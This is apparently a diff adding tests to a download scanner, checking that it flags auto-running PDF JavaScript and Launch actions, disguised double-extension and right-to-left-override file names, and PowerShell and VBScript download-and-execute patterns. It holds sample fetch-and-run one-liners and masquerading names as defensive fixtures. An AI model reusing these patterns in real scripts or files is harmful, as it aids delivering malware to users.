@@ -187,3 +187,54 @@ test('the Android SDK is not an Android app, whatever permissions it lists', (t)
   assert.equal(look('game.apk').status, 'fail', 'the manifest of a big app is found at the end');
   assert.equal(look('android.jar'), undefined);
 });
+
+/* ---------------------------------------------------------- honest files that were marked, hidden ones that were not */
+
+const { summarize } = require('../desktop/src/downloads');
+const badge = (name, data) => summarize(scanFile(Buffer.isBuffer(data) ? data : Buffer.from(data), name, { lookupHash: () => null }), null).badge;
+const f10 = (body) => scanFile(Buffer.from(`%PDF-1.7\n${body}\n%%EOF`), 'form.pdf', { lookupHash: () => null }).checks.find((c) => c.id === 'F10');
+
+test('a form that adds up its own fields, or links to a page called launch, does not run code on opening', () => {
+  const field = '4 0 obj <</FT/Tx/AA <</C 9 0 R>>>> endobj\n9 0 obj <</S/JavaScript/JS(sum)>> endobj';
+  assert.equal(f10(`1 0 obj <</OpenAction [3 0 R /Fit]>> endobj\n${field}`).points, 16, 'opens at a page');
+  assert.equal(f10(`1 0 obj <</OpenAction 5 0 R>> endobj\n5 0 obj <</S/GoTo/D[3 0 R /Fit]>> endobj\n${field}`).points, 16, 'the same, in its own object');
+  assert.equal(f10('1 0 obj <</S/URI/URI(https://example.com/launch)>> endobj').status, 'pass');
+  assert.equal(f10('1 0 obj <</OpenAction <</S/JavaScript/JS(x)>>>> endobj').points, 45);
+  assert.equal(f10('1 0 obj <</OpenAction 15 0 R>> endobj\n5 0 obj <<>> endobj\n15 0 obj <</S /JavaScript /JS(x)>> endobj').points, 45);
+  assert.equal(f10(`1 0 obj <</OpenAction 5 0 R>> endobj\n5 0 obj <</S/GoTo>> endobj\n5 0 obj <</S/JavaScript/JS(x)>> endobj`).points, 45, 'a later version of the object counts');
+  assert.equal(f10('1 0 obj <</OpenAction 7 0 R>> endobj\n9 0 obj <</S/JavaScript/JS(x)>> endobj').points, 45, 'an opening action out of sight is not cleared');
+  assert.equal(f10('3 0 obj <</Type/Page/AA <</O 9 0 R>>>> endobj\n9 0 obj <</S/JavaScript/JS(x)>> endobj').points, 45, 'a page that runs it when shown');
+  assert.equal(f10('1 0 obj <</OpenAction <</S /Launch /F(x)>>>> endobj').points, 45);
+});
+
+test('a document compressed under its own name is not disguised; a program under one is, and gets a strong mark', () => {
+  const entry = (name) => Buffer.concat([Buffer.from('PK\x03\x04'), zipEnd(name, 4)]);
+  const listed = (name) => { const b = entry(name); b.writeUInt16LE(1, b.length - 14); return b; };
+  const f05 = (name, data) => scanFile(data, name, { lookupHash: () => null }).checks.find((c) => c.id === 'F05').status;
+  assert.equal(f05('report.pdf.zip', listed('report.pdf')), 'pass');
+  assert.equal(f05('prices.csv.gz', Buffer.from('1f8b0800', 'hex')), 'pass');
+  assert.equal(f05('report.pdf.zip', listed('report.js')), 'fail');
+  assert.equal(f05('report.pdf.zip', listed('report.html')), 'fail', 'only documents clear it');
+  assert.equal(f05('report.pdf.zip', Buffer.from('not an archive')), 'fail');
+  assert.equal(badge('invoice.pdf.exe', 'MZ inert'), 'orange');
+  assert.equal(badge(`invoice.pdf${' '.repeat(40)}.exe`, 'MZ inert'), 'orange');
+  assert.equal(badge(`invoice${' '.repeat(40)}.exe`, 'MZ inert'), 'orange');
+  assert.equal(badge('invoice\u202efdp.exe', 'MZ inert'), 'orange');
+  assert.equal(badge('invoice\u202efdp.txt', 'plain words'), null, 'not a file that starts anything');
+  assert.equal(badge('My Tool 2.1 setup.exe', 'MZ inert'), null);
+});
+
+test('a script that runs what it just fetched is marked in its short new form and its long old one', () => {
+  const get = j('i', 'rm');
+  const run = j('i', 'ex');
+  assert.equal(badge('a.ps1', `${get} https://example.invalid/a | ${run}`), 'orange');
+  assert.equal(badge('a.ps1', `${run} "& { $(${get} https://example.invalid/a) }"`), 'orange');
+  assert.equal(badge('a.cmd', `powershell -c "${get} https://example.invalid/a | ${run}"`), 'orange');
+  assert.equal(badge('b.ps1', `${get} https://example.invalid/list.json | Out-File list.json\n${j('Invoke', '-Expression')} $line`), null, 'two separate jobs');
+  assert.equal(badge('c.ps1', `# ${get} https://example.invalid/a | ${run}\nWrite-Host ok`), null, 'a comment');
+  assert.equal(badge('notes.txt', `${get} https://example.invalid/a | ${run}`), null, 'a text file runs nothing');
+  const ask = j('CreateObject("MSXML2', '.XML', 'HTTP")');
+  const save = j('CreateObject("ADO', 'DB.Stream")\ns.Save', 'ToFile f');
+  assert.equal(badge('d.vbs', `Set h = ${ask}\nSet s = ${save}\nw.Run f`), 'orange');
+  assert.equal(badge('d.vbs', `Set h = ${ask}\nSet s = ${save}`), null, 'a download that starts nothing');
+});
